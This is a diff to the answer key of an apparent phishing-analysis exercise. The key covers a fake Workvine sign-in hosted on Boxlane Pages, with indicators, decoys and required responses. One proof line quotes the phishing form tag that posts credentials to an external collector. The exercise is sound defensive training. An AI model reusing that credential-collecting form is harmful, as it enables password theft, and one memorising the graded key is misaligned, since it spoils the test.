@@ -7,7 +7,7 @@ export const key: PhishKey = {
     "Credential phishing hosted on a legitimate service. The page is a clean copy of the Workvine sign-in, but it is published on Boxlane Pages, the page-hosting feature of the Boxlane file-sharing service. " +
     "Everything an analyst checks first about the host is clean: boxlane.net is from 2012, has a valid DigiCert certificate and a spotless reputation, because it is a real service. The attacker only rented a page on it. " +
     "The proof is elsewhere: Workvine signs in on workvine.io, never on a file-sharing host; the form posts to inmail-relay.top, registered yesterday; the address was pre-filled from the link; " +
-    "and the proxy shows i.haugen's POST to that host at 09:47, after which the script sent her to the real Workvine feed so nothing looked wrong. Her Workvine password is stolen, and she reuses it on the candidate portal.",
+    "and the proxy shows i.haugen's POST to that host at 09:47, answered with a redirect to the real Workvine feed so nothing looked wrong. Her Workvine password is stolen, and she reuses it on the candidate portal.",
   indicators: [
     {
       spots: ["s1", "s13"], type: "trusted_host_abuse", weight: "required",
@@ -17,7 +17,7 @@ export const key: PhishKey = {
     {
       spots: ["s5", "e2"], type: "form_offsite", weight: "required",
       explain: "The form sends the email and password to inmail-relay.top, neither Boxlane nor Workvine.",
-      proof: "Page source: <form method=\"POST\" action=\"https://inmail-relay.top/api/v2/collect\">; proxy log POST 09:47:31.",
+      proof: "Page source: <form method=\"POST\" action=\"https://inmail-relay.top/api/v2/collect\">; proxy log POST 09:47:31 with an 84-byte request body, then the Workvine sign-in.",
     },
     {
       spots: ["s5"], type: "new_domain", weight: "required",
@@ -31,7 +31,7 @@ export const key: PhishKey = {
     },
     {
       spots: ["s5"], type: "credential_request", weight: "bonus",
-      explain: "The page exists to collect the password; after the POST it forwards to the real Workvine feed to hide what happened.",
+      explain: "The page exists to collect the password; the collector answers the POST with a redirect to the real Workvine feed, which then asks her to sign in again, to hide what happened.",
     },
   ],
   decoys: [
@@ -43,7 +43,7 @@ export const key: PhishKey = {
   ],
   actions: {
     required: [
-      { action: "block_url", targets: ["inmail-relay.top"], wrongTargets: ["boxlane.net", "www.workvine.io"] },
+      { action: "block_url", targets: ["inmail-relay.top", "https://pages.boxlane.net/p/7Qm2xWv9/inmail-view.html?u=i.haugen%40fjordrekrutt.no"], wrongTargets: ["boxlane.net", "www.workvine.io"] },
       { action: "reset_credentials", targets: ["i.haugen"], wrongTargets: ["e.solberg"] },
       "report_brand",
       "check_clicks",
